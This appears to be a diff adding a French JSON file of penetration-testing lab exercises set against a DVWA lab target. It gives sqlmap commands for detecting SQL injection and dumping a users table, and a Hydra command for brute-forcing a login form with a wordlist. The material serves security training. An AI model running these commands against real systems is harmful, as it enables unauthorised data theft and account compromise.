@@ -1,0 +1,73 @@
+{
+  "3": {
+    "title": "Sqlmap — automatiser la détection d’injection SQL",
+    "environment": "Kali Linux (terminal Nyx Shell) — cible : boutique vulnérable (10.10.0.10)",
+    "targets": [
+      {
+        "name": "webserver",
+        "image": "vulnerables/web-dvwa",
+        "ip": "10.10.0.10",
+        "hostname": "shop.lab"
+      }
+    ],
+    "objectives": [
+      "Détecter automatiquement une injection SQL sur un paramètre",
+      "Énumérer bases de données, tables et colonnes",
+      "Extraire le contenu d’une table sensible"
+    ],
+    "steps": [
+      {
+        "title": "Détecter l’injection",
+        "description": "Lance sqlmap sur un paramètre suspect.",
+        "code": "sqlmap -u \"http://10.10.0.10/produit.php?id=1\" --batch"
+      },
+      {
+        "title": "Lister les bases de données",
+        "description": "Énumère les bases accessibles depuis le point d’injection.",
+        "code": "sqlmap -u \"http://10.10.0.10/produit.php?id=1\" --batch --dbs"
+      },
+      {
+        "title": "Lister les tables d’une base",
+        "description": "Cible une base précise et liste ses tables.",
+        "code": "sqlmap -u \"http://10.10.0.10/produit.php?id=1\" --batch -D shop --tables"
+      },
+      {
+        "title": "Extraire une table sensible",
+        "description": "Extrait le contenu complet de la table des utilisateurs.",
+        "code": "sqlmap -u \"http://10.10.0.10/produit.php?id=1\" --batch -D shop -T users --dump"
+      }
+    ]
+  },
+  "5": {
+    "title": "Hydra — automatiser un test d’authentification",
+    "environment": "Kali Linux (terminal Nyx Shell) — cible : formulaire de connexion (10.10.0.10)",
+    "targets": [
+      {
+        "name": "webapp",
+        "image": "vulnerables/web-dvwa",
+        "ip": "10.10.0.10",
+        "hostname": "webapp.lab"
+      }
+    ],
+    "objectives": [
+      "Identifier le message d’échec exact d’un formulaire de connexion",
+      "Construire une commande Hydra ciblant un formulaire web",
+      "Distinguer un test légitime d’un bruteforce non autorisé"
+    ],
+    "steps": [
+      {
+        "title": "Identifier le message d’échec",
+        "description": "Tente une connexion avec des identifiants invalides et note le message exact renvoyé par le formulaire."
+      },
+      {
+        "title": "Construire la commande Hydra",
+        "description": "Lance Hydra contre le formulaire de connexion avec une wordlist.",
+        "code": "hydra -l admin -P /usr/share/wordlists/rockyou.txt 10.10.0.10 http-post-form \"/login.php:username=^USER^&password=^PASS^:Invalid credentials\""
+      },
+      {
+        "title": "Analyser le résultat",
+        "description": "Une fois un identifiant valide trouvé, documente-le et arrête immédiatement toute tentative supplémentaire."
+      }
+    ]
+  }
+}
